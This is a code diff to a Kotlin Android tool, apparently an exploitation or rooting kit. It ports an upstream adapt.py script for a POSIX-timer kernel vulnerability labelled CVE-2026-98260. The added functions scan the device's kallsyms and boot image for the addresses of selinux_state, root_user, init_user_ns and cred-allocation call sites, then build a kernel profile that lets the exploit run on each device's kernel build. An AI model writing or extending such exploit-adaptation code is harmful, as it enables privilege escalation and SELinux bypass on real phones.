@@ -5,7 +5,7 @@ package com.extractkit.app
  * 99490 是 17 键扁平文本：符号型键取本机 kallsyms；hid_sites/wacom_sites/data_sites/skb_site/
  * wacom_hid_str/selinux_avc 不是独立 ELF 符号，按 symtool.py 的方式继承同 KMI 随包模板；
  * cred_site_low21/avc_node_site_low21 从镜像反汇编 BL 返址现算，绝不写死别的 build 的低 21 位。
- * 98260 的 links 是随包 JSON 里的硬编码绝对地址（非符号自适应），单个 boot.img 无法重建，直接判 ✗。
+ * 98260 用上游 adapt.py 算法（5 符号 + 3 BL 返址）从本机 kallsyms 现算 kernel_profile.h profile。
  */
 internal object M6Calib {
 
@@ -44,11 +44,70 @@ internal object M6Calib {
     private val HEADS = intArrayOf(0, 0x1000, 0x2000, 0x3000, 0x4000, 0x8000)
     private const val BL_MASK = 0xFC000000.toInt()
     private const val BL_OPCODE = 0x94000000.toInt()
+    /** 上游 adapt.py 的动态算法：符号、BL 调用点、KASLR link base。 */
+    private const val LINK_BASE = -0x3F80000000L
+    private const val LOW21 = 0x1FFFFFL
+    private val M6_98260_SYMBOLS = listOf(
+        "selinux_state", "root_user", "init_user_ns", "init_groups", "init_ucounts",
+    )
+    private val M6_98260_CALLS = listOf(
+        Triple("timer_site", "do_timer_create", "kmem_cache_alloc_noprof"),
+        Triple("task_site", "copy_process", "kmem_cache_alloc_node_noprof"),
+        Triple("cred_low21", "prepare_creds", "kmem_cache_alloc_noprof"),
+    )
 
     internal fun supported98260(release: String): String = when (release) {
-        G84, G7DB -> "✗ 98260 POSIX-timer：links 是随包硬编码绝对地址（非符号自适应），单个 boot.img 无法重建；需从同 build 官方 M6 包取 98260.json"
-        GEEA -> "✗ 98260 POSIX-timer：$release 上该漏洞已修复（随包 route 不含此 release）"
-        else -> "✗ 98260 POSIX-timer：$release 不在随包 g84ffa/g7db 支持表内"
+        GEEA -> "✗ 98260 POSIX-timer：$release 上该漏洞已修复"
+        else -> "△ 98260 POSIX-timer：可按本机 boot 动态生成 profile（需完整 kallsyms + BL 锚点）"
+    }
+
+    /** 上游 woshigenm/CVE-2026-98260 adapt.py 算法的 Kotlin 移植：从本机 kallsyms + boot 镜像现算 kernel_profile.h 的 12 个字段。 */
+    internal fun generate98260(
+        release: String,
+        kern: ByteArray,
+        syms: Map<String, Long>,
+        relativeBase: Long,
+    ): Pair<String?, String> {
+        val vals = LinkedHashMap<String, String>()
+        val problems = mutableListOf<String>()
+        for (name in M6_98260_SYMBOLS) {
+            val v = syms[name]
+            if (v == null || (v ushr 48) != 0xFFFFL) problems += name
+            else vals[name] = hex(v)
+        }
+        for ((key, fn, alloc) in M6_98260_CALLS) {
+            val targets = allocTargets(syms, alloc)
+            val fnVa = syms[fn]
+            if (fnVa == null || targets.isEmpty()) { problems += key; continue }
+            var ret: Long? = null
+            for (head in HEADS) {
+                ret = firstBlRet(kern, relativeBase, head, fnVa, targets)
+                if (ret != null) break
+            }
+            if (ret == null) { problems += key; continue }
+            if (key == "cred_low21") vals[key] = hex(ret and LOW21)
+            else {
+                vals[key] = hex(ret)
+                vals[key.removeSuffix("site") + "low21"] = hex(ret and LOW21)
+            }
+        }
+        if (problems.isNotEmpty()) {
+            return null to "缺项 ${problems.size} 个：${problems.joinToString()}（需完整 kallsyms 与 BL 锚点）"
+        }
+        val text = """{"release":"$release","label":"ExtractKit $release (static adaptation; runtime pending)","verified":0,"trace_kmem_alloc":0,"trace_kmalloc":0,"trace_mm_page_free":0,"trace_mm_page_alloc":0,"timer_site":${vals.getValue("timer_site")},"timer_low21":${vals.getValue("timer_low21")},"task_site":${vals.getValue("task_site")},"task_low21":${vals.getValue("task_low21")},"cred_low21":${vals.getValue("cred_low21")},"selinux_state":${vals.getValue("selinux_state")},"root_user":${vals.getValue("root_user")},"init_user_ns":${vals.getValue("init_user_ns")},"init_groups":${vals.getValue("init_groups")},"init_ucounts":${vals.getValue("init_ucounts")}}
+"""
+        return text to "12 字段现算（5 符号 + 3 BL 返址；trace×4=0 开机探测，verified=0 未真机验证）"
+    }
+
+    /** _noprof 分配器在 6.1/6.6 不存在，按家族兜底到 kmem_cache_alloc{,_node}。 */
+    private fun allocTargets(syms: Map<String, Long>, preferred: String): Set<Long> {
+        val exact = syms[preferred]
+        if (exact != null) return setOf(exact)
+        val names = if (preferred.contains("_node"))
+            listOf("kmem_cache_alloc_node", "__kmem_cache_alloc_node")
+        else
+            listOf("kmem_cache_alloc", "__kmem_cache_alloc", "kmem_cache_zalloc")
+        return names.mapNotNull { syms[it] }.toSet()
     }
 
     /**
